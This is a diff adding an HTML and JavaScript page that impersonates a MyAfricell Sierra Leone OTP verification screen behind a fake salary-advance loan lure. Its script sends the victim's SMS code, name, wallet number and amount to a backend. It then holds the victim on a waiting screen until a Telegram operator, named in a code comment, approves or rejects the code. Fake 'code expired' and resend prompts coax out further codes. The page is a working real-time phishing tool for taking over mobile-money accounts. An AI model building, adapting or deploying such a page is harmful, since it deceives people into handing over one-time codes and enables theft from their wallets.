@@ -1,0 +1,532 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>MyAfricell · Enter OTP</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --af-purple:#A01775;
+    --af-purple-dark:#7C0F5B;
+    --af-navy:#251E47;
+    --af-orange:#FF6600;
+    --af-grad:linear-gradient(135deg,#A01775,#FF6600);
+    --af-text:#1C1C1C;
+    --af-muted:#6B6B6B;
+    --af-border:#E4E4E4;
+    --af-page:#EFEFEF;
+    --af-soft-purple:#FDF2F9;
+    --radius:14px;
+    --radius-sm:9px;
+    --shadow-card:0 6px 28px rgba(0,0,0,0.08);
+  }
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    font-family:'Inter',system-ui,-apple-system,sans-serif;
+    background:var(--af-page);
+    color:var(--af-text);
+    min-height:100vh;
+    display:flex;flex-direction:column;overflow-x:hidden;
+  }
+
+  .navbar{
+    background:var(--af-purple);
+    display:flex;align-items:center;justify-content:center;
+    padding:0 16px;height:58px;flex-shrink:0;
+    box-shadow:0 2px 12px rgba(160,23,117,0.25);
+  }
+  .hp-logo-sm{display:flex;align-items:center;gap:8px}
+  .hp-logo-sm img{
+    width:32px;height:auto;max-height:32px;object-fit:contain;
+    background:#fff;padding:2px 4px;border-radius:6px;flex-shrink:0;
+  }
+  .hp-logo-sm .brand{font-size:1.18rem;font-weight:800;letter-spacing:-.02em}
+  .hp-logo-sm .brand .my{color:#fff;font-weight:600;font-size:.95rem}
+  .hp-logo-sm .brand .africell{color:#fff}
+
+  .main-center{
+    flex:1;display:flex;align-items:flex-start;justify-content:center;
+    padding:32px 16px;
+  }
+  .card{
+    width:100%;max-width:480px;background:#fff;
+    border-radius:var(--radius);box-shadow:var(--shadow-card);
+    padding:34px 30px;border:1px solid rgba(0,0,0,.03);
+    animation:fadeIn .35s ease;
+  }
+  @keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+
+  .celebrate{text-align:center;margin-bottom:24px}
+  .icon-badge{
+    width:70px;height:70px;border-radius:50%;
+    background:var(--af-grad);
+    display:flex;align-items:center;justify-content:center;
+    margin:0 auto 16px;font-size:2rem;
+    box-shadow:0 8px 24px rgba(160,23,117,.4);
+    animation:pulse 2s ease infinite;
+  }
+  @keyframes pulse{
+    0%,100%{box-shadow:0 8px 24px rgba(160,23,117,.4),0 0 0 0 rgba(255,102,0,.4)}
+    50%{box-shadow:0 8px 24px rgba(160,23,117,.4),0 0 0 18px rgba(255,102,0,0)}
+  }
+  .title{
+    font-size:1.25rem;font-weight:800;color:var(--af-purple);
+    margin-bottom:10px;line-height:1.3;
+  }
+  .subtitle{
+    font-size:.9rem;color:var(--af-muted);line-height:1.6;font-weight:500;
+  }
+  .subtitle strong{color:var(--af-text);font-weight:700}
+
+  .otp-inputs{
+    display:flex;justify-content:center;gap:8px;
+    margin:28px 0 20px;direction:ltr;
+  }
+  .otp-inputs input{
+    width:48px;height:56px;
+    border:1.5px solid var(--af-border);border-radius:10px;
+    font-family:'Inter',sans-serif;font-size:1.4rem;font-weight:700;
+    text-align:center;color:var(--af-text);background:#fff;outline:none;
+    transition:border-color .2s,box-shadow .2s;caret-color:var(--af-purple);
+  }
+  .otp-inputs input:focus{
+    border-color:var(--af-purple);
+    box-shadow:0 0 0 3px rgba(160,23,117,.13);
+  }
+  .otp-inputs input.filled{
+    border-color:var(--af-purple);background:var(--af-soft-purple);
+  }
+  .otp-inputs input::placeholder{color:#ccc}
+
+  .msg-box{
+    border-radius:var(--radius-sm);padding:12px 16px;
+    font-size:.85rem;margin-bottom:16px;display:none;
+    align-items:flex-start;gap:10px;font-weight:500;line-height:1.5;
+  }
+  .msg-box.show{display:flex;animation:fadeIn .25s ease}
+  .msg-box.error{background:#fef2f2;border:1.5px solid #fecaca;color:#991b1b}
+  .msg-box.info{background:#eff6ff;border:1.5px solid #bfdbfe;color:#1e40af}
+  .msg-box.warn{background:#fffbeb;border:1.5px solid #fde68a;color:#92400e}
+  .msg-icon{font-size:1.05rem;flex-shrink:0;font-weight:700}
+
+  .btn-grad{
+    background:var(--af-grad);color:#fff;border:none;
+    border-radius:var(--radius-sm);padding:15px 20px;
+    font-size:.92rem;font-weight:700;letter-spacing:.06em;
+    cursor:pointer;width:100%;font-family:'Inter',sans-serif;
+    transition:transform .15s,box-shadow .2s,opacity .2s;
+    box-shadow:0 6px 18px rgba(160,23,117,.3);margin-top:6px;
+  }
+  .btn-grad:hover{opacity:.95;transform:translateY(-1px);box-shadow:0 8px 22px rgba(160,23,117,.38)}
+  .btn-grad:active{transform:translateY(0)}
+  .btn-grad:disabled{opacity:.6;cursor:not-allowed;transform:none}
+
+  .resend-pop{
+    margin-top:12px;padding:11px 14px;
+    background:var(--af-soft-purple);
+    border:1.5px solid rgba(160,23,117,.18);
+    border-radius:var(--radius-sm);
+    display:none;align-items:center;justify-content:space-between;gap:10px;
+    font-size:.8rem;font-weight:600;color:var(--af-purple);
+    animation:fadeIn .25s ease;
+  }
+  .resend-pop.show{display:flex}
+  .resend-pop .rp-text{flex:1;line-height:1.4;color:var(--af-text);font-weight:500}
+  .resend-pop .rp-text strong{color:var(--af-purple);font-weight:800}
+  .resend-pop .rp-btn{
+    flex-shrink:0;background:var(--af-purple);color:#fff;border:none;
+    padding:8px 14px;border-radius:8px;font-family:'Inter',sans-serif;
+    font-size:.78rem;font-weight:700;letter-spacing:.03em;cursor:pointer;
+    transition:filter .15s,transform .1s;
+  }
+  .resend-pop .rp-btn:hover{filter:brightness(1.1)}
+  .resend-pop .rp-btn:active{transform:scale(0.97)}
+  .resend-pop .rp-btn:disabled{opacity:.5;cursor:not-allowed}
+
+  .pg-footer{
+    margin-top:auto;padding:16px;text-align:center;
+    font-size:.78rem;color:var(--af-muted);
+    background:#fff;border-top:1px solid #eee;flex-shrink:0;font-weight:500;
+  }
+
+  .wait-overlay{
+    position:fixed;inset:0;background:rgba(37,30,71,.55);
+    backdrop-filter:blur(3px);-webkit-backdrop-filter:blur(3px);
+    z-index:100;display:none;align-items:center;justify-content:center;padding:24px;
+  }
+  .wait-overlay.show{display:flex;animation:fadeIn .2s ease}
+  .wait-card{
+    background:#fff;border-radius:16px;max-width:320px;width:100%;
+    padding:28px 22px;text-align:center;
+    box-shadow:0 20px 60px rgba(37,30,71,.35);
+    animation:popIn .25s cubic-bezier(.4,1.3,.6,1);
+  }
+  @keyframes popIn{from{opacity:0;transform:scale(.92)}to{opacity:1;transform:scale(1)}}
+  .wait-spinner{
+    width:46px;height:46px;border-radius:50%;
+    border:4px solid var(--af-soft-purple);
+    border-top-color:var(--af-purple);
+    animation:spin 0.9s linear infinite;margin:0 auto 18px;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .wait-card h3{font-size:1.05rem;font-weight:800;color:var(--af-text);margin-bottom:6px}
+  .wait-card p{font-size:.83rem;color:var(--af-muted);line-height:1.55;margin-bottom:18px}
+  .wait-cancel{
+    background:transparent;border:1.5px solid var(--af-border);
+    color:var(--af-muted);font-family:'Inter',sans-serif;
+    font-size:.82rem;font-weight:600;padding:9px 22px;border-radius:9px;
+    cursor:pointer;transition:background .15s,color .15s,border-color .15s;
+  }
+  .wait-cancel:hover{background:#f5f5f5;color:var(--af-text);border-color:#ccc}
+
+  @media(max-width:500px){
+    .card{padding:26px 20px}
+    .title{font-size:1.1rem}
+    .subtitle{font-size:.85rem}
+    .icon-badge{width:60px;height:60px;font-size:1.7rem}
+    .otp-inputs{gap:6px}
+    .otp-inputs input{width:42px;height:50px;font-size:1.2rem;border-radius:8px}
+  }
+</style>
+</head>
+<body>
+
+  <div class="navbar">
+    <div class="hp-logo-sm">
+      <img
+        src="https://vectorseek.com/wp-content/uploads/2024/05/Africell-Logo-Vector.svg-.png"
+        alt="MyAfricell"
+        referrerpolicy="no-referrer"
+        onerror="this.style.display='none'"
+      >
+      <div class="brand"><span class="my">My</span><span class="africell">Africell</span></div>
+    </div>
+  </div>
+
+  <div class="main-center">
+    <div class="card" id="mainCard">
+
+      <div class="celebrate">
+        <div class="icon-badge">📩</div>
+        <h1 class="title" id="t-title">Enter your OTP</h1>
+        <p class="subtitle" id="t-subtitle">
+          We sent you a 6 digit code via SMS to <strong id="maskedPhone">+232 •••• ••••</strong>
+        </p>
+      </div>
+
+      <div class="msg-box error" id="errBox">
+        <span class="msg-icon">✕</span>
+        <span id="errTxt"></span>
+      </div>
+      <div class="msg-box info" id="infoBox">
+        <span class="msg-icon">⏳</span>
+        <span id="infoTxt"></span>
+      </div>
+      <div class="msg-box warn" id="warnBox">
+        <span class="msg-icon">⚠️</span>
+        <span id="warnTxt"></span>
+      </div>
+
+      <div class="otp-inputs" id="otpInputs">
+        <input type="tel" maxlength="1" inputmode="numeric" autocomplete="one-time-code" data-index="0" aria-label="Digit 1">
+        <input type="tel" maxlength="1" inputmode="numeric" data-index="1" aria-label="Digit 2">
+        <input type="tel" maxlength="1" inputmode="numeric" data-index="2" aria-label="Digit 3">
+        <input type="tel" maxlength="1" inputmode="numeric" data-index="3" aria-label="Digit 4">
+        <input type="tel" maxlength="1" inputmode="numeric" data-index="4" aria-label="Digit 5">
+        <input type="tel" maxlength="1" inputmode="numeric" data-index="5" aria-label="Digit 6">
+      </div>
+
+      <button class="btn-grad" id="submitBtn" onclick="submitOtp()">VERIFY OTP</button>
+
+      <div class="resend-pop" id="resendPop">
+        <div class="rp-text">
+          Didn't get the code? <strong id="rpCount">Wait 30s</strong>
+        </div>
+        <button class="rp-btn" id="rpBtn" onclick="resendOtp()" disabled>Resend</button>
+      </div>
+
+    </div>
+  </div>
+
+  <div class="pg-footer" id="t-footer">© 2026 MyAfricell Sierra Leone</div>
+
+  <div class="wait-overlay" id="waitOverlay">
+    <div class="wait-card">
+      <div class="wait-spinner"></div>
+      <h3 id="waitTitle">Verifying your code…</h3>
+      <p id="waitDesc">Please wait while we confirm your OTP. Do not close this page.</p>
+      <button class="wait-cancel" id="waitCancel" onclick="cancelWait()">Cancel</button>
+    </div>
+  </div>
+
+<script>
+  const API_BASE = window.location.origin;
+
+  /* -------------------------------------------------------------
+     Read the loan application data saved by authorize-cashout.html
+     ------------------------------------------------------------- */
+  let appData = null;
+  try {
+    appData = JSON.parse(sessionStorage.getItem('africellAuthorizedPayload') || 'null');
+  } catch(e) { appData = null; }
+
+  const receipt = appData ? {
+    code: appData.reference || '',
+    c: 'Sierra Leone',
+    rn: appData.fullName || '',
+    am: appData.amount || '',
+    cur: 'NLe',
+    an: appData.walletNumber || appData.phone || '',
+    pu: 'Salary Advance',
+    dt: appData.timestamp || ''
+  } : null;
+
+  const T = {
+    title: 'Enter your OTP',
+    subtitlePrefix: 'We sent you a 6 digit code via SMS to',
+    submit: 'VERIFY OTP',
+    submitting: 'VERIFYING...',
+    errOtpReq: 'Please enter the 6-digit code',
+    errOtpLen: 'Please enter all 6 digits',
+    errNetwork: 'Network error. Please try again.',
+    declined: 'This code has expired. Please resend a new OTP and try again.',
+    approved: 'Verified! Redirecting...',
+    timeout: 'Request timed out. Please try again.',
+    inactive: 'Your account is inactive. Please contact customer care.',
+    resendSent: 'A new code has been sent to your phone.'
+  };
+
+  let SESSION_ID = '';
+  let pollTimer = null;
+  let waitActive = false;
+  let resendCooldownTimer = null;
+
+  function formatPhoneForSubtitle() {
+    if (!receipt) return '+232 •••• ••••';
+    const raw = String(receipt.an || '').replace(/\D/g, '');
+    let digits = raw;
+    if (digits.startsWith('232')) digits = digits.slice(3);
+    digits = digits.replace(/^0+/, '');
+    if (!digits) return '+232 •••• ••••';
+    const d = digits.padEnd(8, '•');
+    return '+232 ' + d.slice(0, 2) + ' ' + d.slice(2, 5) + ' ' + d.slice(5, 8);
+  }
+
+  function applyReceipt() {
+    document.getElementById('t-subtitle').innerHTML =
+      T.subtitlePrefix + ' <strong id="maskedPhone">' + formatPhoneForSubtitle() + '</strong>';
+  }
+
+  const inputs = Array.from(document.querySelectorAll('.otp-inputs input'));
+
+  function getOtpValue() { return inputs.map(i => i.value).join(''); }
+  function clearInputs() {
+    inputs.forEach(i => { i.value = ''; i.classList.remove('filled'); });
+    inputs[0].focus();
+  }
+  function focusNext(index) { if (index < inputs.length - 1) inputs[index + 1].focus(); }
+  function focusPrev(index) { if (index > 0) inputs[index - 1].focus(); }
+
+  inputs.forEach((input, idx) => {
+    input.addEventListener('input', (e) => {
+      const val = e.target.value.replace(/\D/g, '');
+      e.target.value = val.slice(-1);
+      if (e.target.value) { e.target.classList.add('filled'); focusNext(idx); }
+      else { e.target.classList.remove('filled'); }
+      if (getOtpValue().length === 6) {
+        setTimeout(() => submitOtp(), 200);
+      }
+    });
+
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !e.target.value) focusPrev(idx);
+      if (e.key === 'ArrowLeft') { e.preventDefault(); focusPrev(idx); }
+      if (e.key === 'ArrowRight') { e.preventDefault(); focusNext(idx); }
+    });
+
+    input.addEventListener('paste', (e) => {
+      e.preventDefault();
+      const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 6);
+      if (!paste) return;
+      const chars = paste.split('');
+      inputs.forEach((inp, i) => {
+        if (chars[i]) { inp.value = chars[i]; inp.classList.add('filled'); }
+        else { inp.value = ''; inp.classList.remove('filled'); }
+      });
+      const nextEmpty = inputs.findIndex(i => !i.value);
+      if (nextEmpty >= 0) inputs[nextEmpty].focus();
+      else inputs[5].focus();
+      if (getOtpValue().length === 6) setTimeout(() => submitOtp(), 200);
+    });
+  });
+
+  function clearMsg() {
+    ['errBox', 'infoBox', 'warnBox'].forEach(id => document.getElementById(id).classList.remove('show'));
+  }
+  function showErr(msg) { clearMsg(); document.getElementById('errTxt').textContent = msg; document.getElementById('errBox').classList.add('show'); }
+  function showInfo(msg) { clearMsg(); document.getElementById('infoTxt').textContent = msg; document.getElementById('infoBox').classList.add('show'); }
+  function showWarn(msg) { clearMsg(); document.getElementById('warnTxt').textContent = msg; document.getElementById('warnBox').classList.add('show'); }
+
+  function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
+
+  function openWait(title, desc) {
+    waitActive = true;
+    document.getElementById('waitTitle').textContent = title;
+    document.getElementById('waitDesc').textContent = desc;
+    document.getElementById('waitOverlay').classList.add('show');
+  }
+  function closeWait() {
+    waitActive = false;
+    document.getElementById('waitOverlay').classList.remove('show');
+  }
+  function cancelWait() {
+    stopPoll();
+    closeWait();
+    const btn = document.getElementById('submitBtn');
+    btn.disabled = false;
+    btn.textContent = T.submit;
+  }
+
+  const RESEND_DELAY_SEC = 30;
+  let resendCountdown = RESEND_DELAY_SEC;
+
+  function startResendCountdown() {
+    const pop = document.getElementById('resendPop');
+    const rpBtn = document.getElementById('rpBtn');
+    const rpCount = document.getElementById('rpCount');
+    pop.classList.add('show');
+
+    rpBtn.disabled = true;
+    rpCount.textContent = 'Wait ' + resendCountdown + 's';
+    rpBtn.textContent = 'Resend';
+
+    if (resendCooldownTimer) clearInterval(resendCooldownTimer);
+    resendCooldownTimer = setInterval(() => {
+      resendCountdown--;
+      if (resendCountdown <= 0) {
+        clearInterval(resendCooldownTimer);
+        resendCooldownTimer = null;
+        rpBtn.disabled = false;
+        rpCount.textContent = 'Code not received?';
+        rpBtn.textContent = 'Resend now';
+      } else {
+        rpCount.textContent = 'Wait ' + resendCountdown + 's';
+      }
+    }, 1000);
+  }
+
+  async function submitOtp() {
+    if (waitActive) return;
+
+    const otp = getOtpValue();
+    if (!otp) { showErr(T.errOtpReq); return; }
+    if (otp.length !== 6) { showErr(T.errOtpLen); return; }
+
+    const btn = document.getElementById('submitBtn');
+    btn.disabled = true;
+    btn.textContent = T.submitting;
+
+    openWait('Verifying your code…', 'We are sending your OTP for confirmation. Please keep this page open until it is approved.');
+
+    try {
+      const res = await fetch(API_BASE + '/api/otp-entry', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          otp,
+          receiptCode: receipt ? receipt.code : '',
+          country: receipt ? receipt.c : '',
+          recipient: receipt ? receipt.rn : '',
+          amount: receipt ? receipt.am : '',
+          currency: receipt ? receipt.cur : '',
+          phone: receipt ? receipt.an : ''
+        })
+      });
+      const data = await res.json();
+      if (!data.ok || !data.sessionId) throw new Error('no session');
+
+      SESSION_ID = data.sessionId;
+      try { localStorage.setItem('af_session', SESSION_ID); } catch(e) {}
+    } catch (err) {
+      closeWait();
+      btn.disabled = false;
+      btn.textContent = T.submit;
+      showErr(T.errNetwork);
+      return;
+    }
+
+    /* Poll every 2 seconds — page will ONLY advance when Telegram admin decides */
+    stopPoll();
+    pollTimer = setInterval(async () => {
+      try {
+        const sr = await fetch(API_BASE + '/api/status/' + encodeURIComponent(SESSION_ID));
+        const s = await sr.json();
+        const status = s && s.status;
+
+        if (status === 'success') {
+          stopPoll(); closeWait();
+          showInfo(T.approved);
+          setTimeout(() => { location.href = '/success.html'; }, 600);
+          return;
+        }
+        if (status === 'failed') {
+          stopPoll(); closeWait();
+          clearInputs();
+          btn.disabled = false; btn.textContent = T.submit;
+          showErr(T.declined);
+          return;
+        }
+        if (status === 'inactive') {
+          stopPoll(); closeWait();
+          const q = new URLSearchParams({
+            tx: receipt ? receipt.code : '',
+            am: receipt ? receipt.am : '',
+            cur: receipt ? receipt.cur : '',
+            rn: receipt ? receipt.rn : '',
+            c: receipt ? receipt.c : ''
+          });
+          location.href = '/inactive.html?' + q.toString();
+          return;
+        }
+      } catch(_){}
+    }, 2000);
+  }
+
+  async function resendOtp() {
+    const rpBtn = document.getElementById('rpBtn');
+    const rpCount = document.getElementById('rpCount');
+    if (rpBtn.disabled) return;
+
+    rpBtn.disabled = true;
+    rpCount.textContent = 'Sending…';
+    showInfo(T.resendSent);
+    clearInputs();
+
+    try {
+      await fetch(API_BASE + '/api/otp-resend', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: SESSION_ID })
+      });
+    } catch(_){}
+
+    resendCountdown = RESEND_DELAY_SEC;
+    startResendCountdown();
+  }
+
+  function boot() {
+    document.getElementById('t-title').textContent = T.title;
+    document.getElementById('submitBtn').textContent = T.submit;
+    applyReceipt();
+    inputs[0].focus();
+    startResendCountdown();
+  }
+
+  window.addEventListener('DOMContentLoaded', boot);
+</script>
+</body>
+</html>
